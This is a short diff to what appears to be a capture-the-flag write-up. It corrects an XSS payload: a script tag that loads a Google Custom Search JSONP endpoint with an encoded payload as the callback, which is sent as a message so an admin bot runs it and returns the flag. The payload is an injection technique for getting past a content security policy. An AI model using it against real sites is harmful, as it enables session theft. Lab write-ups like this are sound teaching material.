@@ -45,7 +45,7 @@ encodeURIComponent(<insert the payload from above>)    # in dev console
 3. **Send the script as message.content to the admin (recipient):**
 
 ```bash
-<script src "https://www.googleapis.com/customsearch/v1?callback=ENCODED_PAYLOAD"></script>
+<script src="https://www.googleapis.com/customsearch/v1?callback=ENCODED_PAYLOAD"></script>
 ```
 
 A few seconds later you get a message back from the admin bot with the flag.
